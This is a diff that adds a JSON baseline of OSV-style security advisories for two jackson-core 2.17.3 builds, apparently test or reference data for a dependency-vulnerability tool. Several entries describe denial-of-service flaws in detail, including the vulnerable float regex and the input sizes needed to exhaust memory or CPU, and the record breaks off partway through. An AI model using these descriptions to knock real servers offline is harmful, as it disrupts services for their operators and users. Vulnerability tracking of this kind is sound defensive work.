@@ -1,0 +1,2539 @@
+{
+ "baseline": {
+  "purls": {
+   "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00005": {
+    "advisories": [
+     {
+      "document_id": "GHSA-7hhh-6rmp-j9qf",
+      "identifier": "GHSA-7hhh-6rmp-j9qf",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-01T15:20:27Z",
+      "published": "2026-10-01T15:20:27Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-7hhh-6rmp-j9qf",
+         "identifier": "GHSA-7hhh-6rmp-j9qf",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-01T15:20:27Z",
+         "published": "2026-10-01T15:20:27Z",
+         "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() missing maxErrorTokenLength limit -> unbounded StringBuilder growth (DoS)",
+         "uuid": "urn:uuid:f4de5444-6f67-4b8d-8a9d-dc9a405168b5",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.11",
+         "2.21.7",
+         "2.22.3"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         },
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.11",
+         "low_inclusive": true,
+         "low_version": "2.8.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 7.5,
+          "severity": "high",
+          "type": "3.1"
+         },
+         "cwes": [
+          "CWE-770",
+          "CWE-400"
+         ],
+         "description": "UTF8DataInputJsonParser._reportInvalidToken() in FasterXML jackson-core builds the offending-token text for its error message by appending Java identifier characters to a StringBuilder in a loop that has no upper bound. Unlike the three sibling parser implementations, including UTF8StreamJsonParser, it never consults ErrorReportConfiguration.getMaxErrorTokenLength() (default 256). A malformed token supplied to a parser created through JsonFactory.createParser(DataInput) is therefore accumulated in full. No StreamReadConstraints setting mitigates this: maxDocumentLength cannot be applied to DataInput sources at all, and maxStringLength does not cover this path because the accumulation bypasses ReadConstrainedTextBuffer. The reporter measured a 20,000,109-character exception message from a 20-million-character malformed token on the DataInput path, against 367 characters for identical input on the InputStream path. Scaling the payload drives the StringBuilder, which also incurs byte-to-char expansion and internal array doubling, to many times the raw payload size and can trigger OutOfMemoryError for the whole JVM. UTF8DataInputJsonParser was introduced in 2.8.0 together with createParser(DataInput); releases before 2.8.0 do not contain the affected class.",
+         "discovered": null,
+         "identifier": "CVE-2026-89425",
+         "modified": "2026-09-23T14:00:42.979Z",
+         "normative": true,
+         "published": "2026-09-23T02:06:10.571Z",
+         "released": null,
+         "reserved": "2026-09-11T18:31:50.311Z",
+         "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() does not honor maxErrorTokenLength, allowing unbounded StringBuilder growth",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() missing maxErrorTokenLength limit -> unbounded StringBuilder growth (DoS)",
+      "uuid": "urn:uuid:f4de5444-6f67-4b8d-8a9d-dc9a405168b5",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-72hv-8253-57qq",
+      "identifier": "GHSA-72hv-8253-57qq",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-09-01T18:57:17Z",
+      "published": "2026-02-28T02:01:05Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-72hv-8253-57qq",
+         "identifier": "GHSA-72hv-8253-57qq",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-09-01T18:57:17Z",
+         "published": "2026-02-28T02:01:05Z",
+         "title": "jackson-core: Number Length Constraint Bypass in Async Parser Leads to Potential DoS Condition",
+         "uuid": "urn:uuid:90aa8858-082e-4779-825b-c9d2b5ab54da",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.6",
+         "2.21.1"
+        ],
+        "scores": [
+         {
+          "severity": "medium",
+          "type": "4.0",
+          "value": 6.9,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N"
+         },
+         {
+          "severity": "medium",
+          "type": "4.0",
+          "value": 6.9,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.6",
+         "low_inclusive": true,
+         "low_version": "2.15.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 6.9,
+          "severity": "medium",
+          "type": "4.0"
+         },
+         "cwes": [
+          "CWE-770"
+         ],
+         "description": "The non-blocking (asynchronous) JSON parser in jackson-core does not enforce the maxNumberLength constraint defined in StreamReadConstraints (default: 1000 characters). An attacker able to submit JSON to an application that uses the async parser API can supply a number token of arbitrary length, leading to excessive memory allocation and potential CPU exhaustion, resulting in a denial of service.\n\n\n\nThe synchronous parser enforces this limit correctly, so the constraint is applied inconsistently depending on which parsing API the application uses.\n\n\n\nRoot cause: the async parsing path in NonBlockingUtf8JsonParserBase and related classes never invokes the number length validation methods. Number parsing methods such as _finishNumberIntegralPart() accumulate digits into the TextBuffer without any length check, then call _valueComplete() to finalize the token. _valueComplete() does not call resetInt() or resetFloat(), which are the methods in ParserBase where validateIntegerLength() and validateFPLength() are performed. Because that validation step is skipped, maxNumberLength is never enforced on the async code path.\n\n\n\nImpact: an attacker sending a JSON document containing an arbitrarily long number to an application using the async parser (for example a Spring WebFlux or other reactive application) can cause unbounded allocation in the TextBuffer and an OutOfMemoryError. If the application subsequently calls getBigIntegerValue() or getDecimalValue(), the JVM may additionally be tied up in O(n^2) BigInteger parsing, causing CPU-based denial of service.\n\n\n\nNo privileges or user interaction beyond the ability to submit data for parsing are required.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from version 2.15.0 through 2.18.5 and from 2.19.0 through 2.21.0, and tools.jackson.core:jackson-core from 3.0.0 through 3.0.x.\n\n\n\nVersions prior to 2.15.0 are not affected, because StreamReadConstraints -- which defines the maxNumberLength setting -- was first introduced in jackson-core 2.15.0, so no such constraint exists to be bypassed in earlier releases. Note that GHSA-72hv-8253-57qq records the lower bound of the affected 2.x range as 2.0.0.",
+         "discovered": null,
+         "identifier": "CVE-2026-18401",
+         "modified": "2026-08-04T17:59:07.408Z",
+         "normative": true,
+         "published": "2026-08-04T14:23:27.174Z",
+         "released": null,
+         "reserved": "2026-07-30T15:20:53.701Z",
+         "title": "jackson-core: Number length constraint bypass in non-blocking (async) JSON parser leads to potential denial of service",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": "jackson-core: Number Length Constraint Bypass in Async Parser Leads to Potential DoS Condition",
+      "uuid": "urn:uuid:90aa8858-082e-4779-825b-c9d2b5ab54da",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-p6pp-m3f8-5c89",
+      "identifier": "GHSA-p6pp-m3f8-5c89",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-01T15:19:22Z",
+      "published": "2026-10-01T15:19:21Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-p6pp-m3f8-5c89",
+         "identifier": "GHSA-p6pp-m3f8-5c89",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-01T15:19:22Z",
+         "published": "2026-10-01T15:19:21Z",
+         "title": " jackson-core: ReDoS: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber()",
+         "uuid": "urn:uuid:6873bf97-ae5d-4c90-9cbe-de0d848c38b3",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.11",
+         "2.21.7",
+         "2.22.3"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         },
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.11",
+         "low_inclusive": true,
+         "low_version": "2.17.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 7.5,
+          "severity": "high",
+          "type": "3.1"
+         },
+         "cwes": [
+          "CWE-1333",
+          "CWE-400"
+         ],
+         "description": "NumberInput.looksLikeValidNumber() in FasterXML jackson-core pre-validates \"stringified numbers\" with two regular expressions: PATTERN_FLOAT ([+-]?[0-9]*[\\.]?[0-9]+([eE][+-]?[0-9]+)?), present since 2.17.0, and PATTERN_FLOAT_TRAILING_DOT, added in 2.17.2. PATTERN_FLOAT places adjacent quantifiers over the same character class -- an optional [0-9]* run, an optional dot, then a required [0-9]+ run -- so input that ultimately fails to match forces Java's backtracking engine to retry every possible split point of the digit run.\u00a0\n\n\n\nMatching cost therefore grows with the square of the input length.\u00a0\n\n\n\nAn attacker who can supply JSON that an application deserializes into a numeric target type reaches this method through jackson-databind's default String-to-number coercion (StdDeserializer and NumberDeserializers for BigDecimal, BigInteger, Double and Float).\u00a0\n\n\n\nBecause StreamReadConstraints.maxStringLength defaults to 20,000,000 characters, no constraint bounds the input before it reaches the regex.\u00a0\n\n\n\nTesting by the reporter confirmed O(n^2) growth across five consecutive input-size doublings, with a single 160,000-character string consuming roughly 74 seconds in one call; a small number of concurrent requests of ordinary body size can therefore exhaust a server's request-handling thread pool.\u00a0\n\n\n\nThe affected method does not exist before 2.17.0, so 2.16.x and earlier releases are not affected.\u00a0\n\n\n\nThe fix replaces both regular expressions with a hand-rolled single-pass scan.",
+         "discovered": null,
+         "identifier": "CVE-2026-89407",
+         "modified": "2026-09-22T15:52:44.881Z",
+         "normative": true,
+         "published": "2026-09-22T14:53:20.999Z",
+         "released": null,
+         "reserved": "2026-09-11T16:07:58.141Z",
+         "title": "jackson-core: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber() enables ReDoS",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": " jackson-core: ReDoS: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber()",
+      "uuid": "urn:uuid:6873bf97-ae5d-4c90-9cbe-de0d848c38b3",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-r7wm-3cxj-wff9",
+      "identifier": "GHSA-r7wm-3cxj-wff9",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-02T23:08:41Z",
+      "published": "2026-07-21T21:58:53Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-r7wm-3cxj-wff9",
+         "identifier": "GHSA-r7wm-3cxj-wff9",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-02T23:08:41Z",
+         "published": "2026-07-21T21:58:53Z",
+         "title": "jackson-core: Async parser maxNumberLength bypass via chunked digit accumulation (incomplete fix for GHSA-72hv-8253-57qq)",
+         "uuid": "urn:uuid:2c66c0cd-e8c3-427e-8217-d4e07813c80c",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.8",
+         "2.21.4"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "4.0",
+          "value": 8.7,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N"
+         },
+         {
+          "severity": "high",
+          "type": "4.0",
+          "value": 8.7,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.8",
+         "low_inclusive": true,
+         "low_version": "0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 8.7,
+          "severity": "high",
+          "type": "4.0"
+         },
+         "cwes": [
+          "CWE-770"
+         ],
+         "description": "The fix released in jackson-core 2.18.6 and 2.21.1 for CVE-2026-18401 (GHSA-72hv-8253-57qq, number length constraint bypass in the non-blocking parser) is incomplete. This record covers the remaining bypass.\n\nThe earlier fix wired validateIntegerLength() into a new _setIntLength() helper and invoked it wherever the integer portion of a number is decided: a terminator byte arrives, a '.' or 'e'/'E' is seen, or input ends inside a fully buffered value. It was not invoked on the attacker-relevant path where the parser runs out of input while still inside the MINOR_NUMBER_INTEGER_DIGITS minor state and returns NOT_AVAILABLE to the caller.\n\nAs a result, an attacker who streams JSON to a non-blocking parser in many small chunks, without ever sending a terminator byte, keeps the parser inside MINOR_NUMBER_INTEGER_DIGITS indefinitely. _textBuffer.expandCurrentSegment() grows the accumulator on every chunk while validateIntegerLength() is never called. The accumulator is bounded only by maxStringLength (20 MiB by default) rather than by maxNumberLength (1000 by default), an amplification of roughly 20,000x over the documented limit. Because Java char values occupy two bytes, a single connection can be driven to approximately 40 MiB of heap before the validator finally fires when the value completes.\n\nThe equivalent fraction-path code is correct: _finishFloatFraction() calls _setFractLength() before its NOT_AVAILABLE return. The missing call affects the integer-digit paths in _startPositiveNumber(), _startNegativeNumber() and _finishNumberIntegralPart() in NonBlockingUtf8JsonParserBase.\n\nImpact: reactive frameworks such as Spring WebFlux/Reactor, Quarkus, Helidon and Vert.x feed inbound HTTP or gRPC bytes to the async parser as they arrive, which is precisely the chunked-feed shape required. Operators who set StreamReadConstraints.maxNumberLength expecting it to cap memory per number value do not get that guarantee; memory accumulates per concurrent connection and attacker-controlled concurrency can exhaust the JVM heap. The synchronous parsers (UTF8StreamJsonParser, ReaderBasedJsonParser) and the async parser operating on complete input are not affected.\n\nExploitation requires only the ability to stream data to a parsing endpoint; no privileges or user interaction are needed.\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from version 2.15.0 through 2.18.7, and from 2.19.0 through 2.21.3, and tools.jackson.core:jackson-core from 3.0.0 through 3.1.3. Versions prior to 2.15.0 are not affected, because StreamReadConstraints -- which defines the maxNumberLength setting -- was first introduced in jackson-core 2.15.0, so no such constraint exists to be bypassed in earlier releases. Note that GHSA-r7wm-3cxj-wff9 states the affected 2.x range without a lower bound. The 2.22.x and 3.2.x release lines are not affected: those branches were created after the fix commit landed on 2026-05-21 and therefore contain it from their initial releases (2.22.0, tagged 2026-06-03, and 3.2.0, tagged 2026-06-08).",
+         "discovered": null,
+         "identifier": "CVE-2026-68494",
+         "modified": "2026-08-05T01:39:56.955Z",
+         "normative": true,
+         "published": "2026-08-04T14:39:14.471Z",
+         "released": null,
+         "reserved": "2026-07-30T15:20:37.472Z",
+         "title": "jackson-core: Async parser maxNumberLength bypass via chunked digit accumulation (incomplete fix for CVE-2026-18401 / GHSA-72hv-8253-57qq)",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": "jackson-core: Async parser maxNumberLength bypass via chunked digit accumulation (incomplete fix for GHSA-72hv-8253-57qq)",
+      "uuid": "urn:uuid:2c66c0cd-e8c3-427e-8217-d4e07813c80c",
+      "withdrawn": null
+     }
+    ],
+    "base": {
+     "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core",
+     "uuid": "3d52e8ff-d4e2-5fff-b783-b9b09962cbcb"
+    },
+    "licenses": [],
+    "licenses_ref_mapping": [],
+    "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00005",
+    "uuid": "d4a90ac4-f26f-5304-be02-491f043e1073",
+    "version": {
+     "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00005",
+     "uuid": "d4a90ac4-f26f-5304-be02-491f043e1073",
+     "version": "2.17.3.rhlw-00005"
+    }
+   },
+   "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00006": {
+    "advisories": [
+     {
+      "document_id": "GHSA-7hhh-6rmp-j9qf",
+      "identifier": "GHSA-7hhh-6rmp-j9qf",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-01T15:20:27Z",
+      "published": "2026-10-01T15:20:27Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-7hhh-6rmp-j9qf",
+         "identifier": "GHSA-7hhh-6rmp-j9qf",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-01T15:20:27Z",
+         "published": "2026-10-01T15:20:27Z",
+         "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() missing maxErrorTokenLength limit -> unbounded StringBuilder growth (DoS)",
+         "uuid": "urn:uuid:f4de5444-6f67-4b8d-8a9d-dc9a405168b5",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.11",
+         "2.21.7",
+         "2.22.3"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         },
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.11",
+         "low_inclusive": true,
+         "low_version": "2.8.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 7.5,
+          "severity": "high",
+          "type": "3.1"
+         },
+         "cwes": [
+          "CWE-770",
+          "CWE-400"
+         ],
+         "description": "UTF8DataInputJsonParser._reportInvalidToken() in FasterXML jackson-core builds the offending-token text for its error message by appending Java identifier characters to a StringBuilder in a loop that has no upper bound. Unlike the three sibling parser implementations, including UTF8StreamJsonParser, it never consults ErrorReportConfiguration.getMaxErrorTokenLength() (default 256). A malformed token supplied to a parser created through JsonFactory.createParser(DataInput) is therefore accumulated in full. No StreamReadConstraints setting mitigates this: maxDocumentLength cannot be applied to DataInput sources at all, and maxStringLength does not cover this path because the accumulation bypasses ReadConstrainedTextBuffer. The reporter measured a 20,000,109-character exception message from a 20-million-character malformed token on the DataInput path, against 367 characters for identical input on the InputStream path. Scaling the payload drives the StringBuilder, which also incurs byte-to-char expansion and internal array doubling, to many times the raw payload size and can trigger OutOfMemoryError for the whole JVM. UTF8DataInputJsonParser was introduced in 2.8.0 together with createParser(DataInput); releases before 2.8.0 do not contain the affected class.",
+         "discovered": null,
+         "identifier": "CVE-2026-89425",
+         "modified": "2026-09-23T14:00:42.979Z",
+         "normative": true,
+         "published": "2026-09-23T02:06:10.571Z",
+         "released": null,
+         "reserved": "2026-09-11T18:31:50.311Z",
+         "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() does not honor maxErrorTokenLength, allowing unbounded StringBuilder growth",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": "jackson-core: UTF8DataInputJsonParser._reportInvalidToken() missing maxErrorTokenLength limit -> unbounded StringBuilder growth (DoS)",
+      "uuid": "urn:uuid:f4de5444-6f67-4b8d-8a9d-dc9a405168b5",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-72hv-8253-57qq",
+      "identifier": "GHSA-72hv-8253-57qq",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-09-01T18:57:17Z",
+      "published": "2026-02-28T02:01:05Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-72hv-8253-57qq",
+         "identifier": "GHSA-72hv-8253-57qq",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-09-01T18:57:17Z",
+         "published": "2026-02-28T02:01:05Z",
+         "title": "jackson-core: Number Length Constraint Bypass in Async Parser Leads to Potential DoS Condition",
+         "uuid": "urn:uuid:90aa8858-082e-4779-825b-c9d2b5ab54da",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.6",
+         "2.21.1"
+        ],
+        "scores": [
+         {
+          "severity": "medium",
+          "type": "4.0",
+          "value": 6.9,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N"
+         },
+         {
+          "severity": "medium",
+          "type": "4.0",
+          "value": 6.9,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.6",
+         "low_inclusive": true,
+         "low_version": "2.15.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 6.9,
+          "severity": "medium",
+          "type": "4.0"
+         },
+         "cwes": [
+          "CWE-770"
+         ],
+         "description": "The non-blocking (asynchronous) JSON parser in jackson-core does not enforce the maxNumberLength constraint defined in StreamReadConstraints (default: 1000 characters). An attacker able to submit JSON to an application that uses the async parser API can supply a number token of arbitrary length, leading to excessive memory allocation and potential CPU exhaustion, resulting in a denial of service.\n\n\n\nThe synchronous parser enforces this limit correctly, so the constraint is applied inconsistently depending on which parsing API the application uses.\n\n\n\nRoot cause: the async parsing path in NonBlockingUtf8JsonParserBase and related classes never invokes the number length validation methods. Number parsing methods such as _finishNumberIntegralPart() accumulate digits into the TextBuffer without any length check, then call _valueComplete() to finalize the token. _valueComplete() does not call resetInt() or resetFloat(), which are the methods in ParserBase where validateIntegerLength() and validateFPLength() are performed. Because that validation step is skipped, maxNumberLength is never enforced on the async code path.\n\n\n\nImpact: an attacker sending a JSON document containing an arbitrarily long number to an application using the async parser (for example a Spring WebFlux or other reactive application) can cause unbounded allocation in the TextBuffer and an OutOfMemoryError. If the application subsequently calls getBigIntegerValue() or getDecimalValue(), the JVM may additionally be tied up in O(n^2) BigInteger parsing, causing CPU-based denial of service.\n\n\n\nNo privileges or user interaction beyond the ability to submit data for parsing are required.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from version 2.15.0 through 2.18.5 and from 2.19.0 through 2.21.0, and tools.jackson.core:jackson-core from 3.0.0 through 3.0.x.\n\n\n\nVersions prior to 2.15.0 are not affected, because StreamReadConstraints -- which defines the maxNumberLength setting -- was first introduced in jackson-core 2.15.0, so no such constraint exists to be bypassed in earlier releases. Note that GHSA-72hv-8253-57qq records the lower bound of the affected 2.x range as 2.0.0.",
+         "discovered": null,
+         "identifier": "CVE-2026-18401",
+         "modified": "2026-08-04T17:59:07.408Z",
+         "normative": true,
+         "published": "2026-08-04T14:23:27.174Z",
+         "released": null,
+         "reserved": "2026-07-30T15:20:53.701Z",
+         "title": "jackson-core: Number length constraint bypass in non-blocking (async) JSON parser leads to potential denial of service",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": "jackson-core: Number Length Constraint Bypass in Async Parser Leads to Potential DoS Condition",
+      "uuid": "urn:uuid:90aa8858-082e-4779-825b-c9d2b5ab54da",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-p6pp-m3f8-5c89",
+      "identifier": "GHSA-p6pp-m3f8-5c89",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-01T15:19:22Z",
+      "published": "2026-10-01T15:19:21Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-p6pp-m3f8-5c89",
+         "identifier": "GHSA-p6pp-m3f8-5c89",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-01T15:19:22Z",
+         "published": "2026-10-01T15:19:21Z",
+         "title": " jackson-core: ReDoS: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber()",
+         "uuid": "urn:uuid:6873bf97-ae5d-4c90-9cbe-de0d848c38b3",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.11",
+         "2.21.7",
+         "2.22.3"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         },
+         {
+          "severity": "high",
+          "type": "3.1",
+          "value": 7.5,
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.11",
+         "low_inclusive": true,
+         "low_version": "2.17.0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 7.5,
+          "severity": "high",
+          "type": "3.1"
+         },
+         "cwes": [
+          "CWE-1333",
+          "CWE-400"
+         ],
+         "description": "NumberInput.looksLikeValidNumber() in FasterXML jackson-core pre-validates \"stringified numbers\" with two regular expressions: PATTERN_FLOAT ([+-]?[0-9]*[\\.]?[0-9]+([eE][+-]?[0-9]+)?), present since 2.17.0, and PATTERN_FLOAT_TRAILING_DOT, added in 2.17.2. PATTERN_FLOAT places adjacent quantifiers over the same character class -- an optional [0-9]* run, an optional dot, then a required [0-9]+ run -- so input that ultimately fails to match forces Java's backtracking engine to retry every possible split point of the digit run.\u00a0\n\n\n\nMatching cost therefore grows with the square of the input length.\u00a0\n\n\n\nAn attacker who can supply JSON that an application deserializes into a numeric target type reaches this method through jackson-databind's default String-to-number coercion (StdDeserializer and NumberDeserializers for BigDecimal, BigInteger, Double and Float).\u00a0\n\n\n\nBecause StreamReadConstraints.maxStringLength defaults to 20,000,000 characters, no constraint bounds the input before it reaches the regex.\u00a0\n\n\n\nTesting by the reporter confirmed O(n^2) growth across five consecutive input-size doublings, with a single 160,000-character string consuming roughly 74 seconds in one call; a small number of concurrent requests of ordinary body size can therefore exhaust a server's request-handling thread pool.\u00a0\n\n\n\nThe affected method does not exist before 2.17.0, so 2.16.x and earlier releases are not affected.\u00a0\n\n\n\nThe fix replaces both regular expressions with a hand-rolled single-pass scan.",
+         "discovered": null,
+         "identifier": "CVE-2026-89407",
+         "modified": "2026-09-22T15:52:44.881Z",
+         "normative": true,
+         "published": "2026-09-22T14:53:20.999Z",
+         "released": null,
+         "reserved": "2026-09-11T16:07:58.141Z",
+         "title": "jackson-core: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber() enables ReDoS",
+         "withdrawn": null
+        }
+       }
+      ],
+      "title": " jackson-core: ReDoS: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber()",
+      "uuid": "urn:uuid:6873bf97-ae5d-4c90-9cbe-de0d848c38b3",
+      "withdrawn": null
+     },
+     {
+      "document_id": "GHSA-r7wm-3cxj-wff9",
+      "identifier": "GHSA-r7wm-3cxj-wff9",
+      "issuer": null,
+      "labels": {
+       "source": "TrustifyContext",
+       "type": "osv"
+      },
+      "modified": "2026-10-02T23:08:41Z",
+      "published": "2026-07-21T21:58:53Z",
+      "status": [
+       {
+        "advisory": {
+         "document_id": "GHSA-r7wm-3cxj-wff9",
+         "identifier": "GHSA-r7wm-3cxj-wff9",
+         "issuer": null,
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "osv"
+         },
+         "modified": "2026-10-02T23:08:41Z",
+         "published": "2026-07-21T21:58:53Z",
+         "title": "jackson-core: Async parser maxNumberLength bypass via chunked digit accumulation (incomplete fix for GHSA-72hv-8253-57qq)",
+         "uuid": "urn:uuid:2c66c0cd-e8c3-427e-8217-d4e07813c80c",
+         "withdrawn": null
+        },
+        "context": null,
+        "fixed_versions": [
+         "2.18.8",
+         "2.21.4"
+        ],
+        "scores": [
+         {
+          "severity": "high",
+          "type": "4.0",
+          "value": 8.7,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N"
+         },
+         {
+          "severity": "high",
+          "type": "4.0",
+          "value": 8.7,
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N"
+         }
+        ],
+        "status": "affected",
+        "version_range": {
+         "high_inclusive": false,
+         "high_version": "2.18.8",
+         "low_inclusive": true,
+         "low_version": "0",
+         "version_scheme_id": "maven"
+        },
+        "vulnerability": {
+         "base_score": {
+          "score": 8.7,
+          "severity": "high",
+          "type": "4.0"
+         },
+         "cwes": [
+          "CWE-770"
+         ],
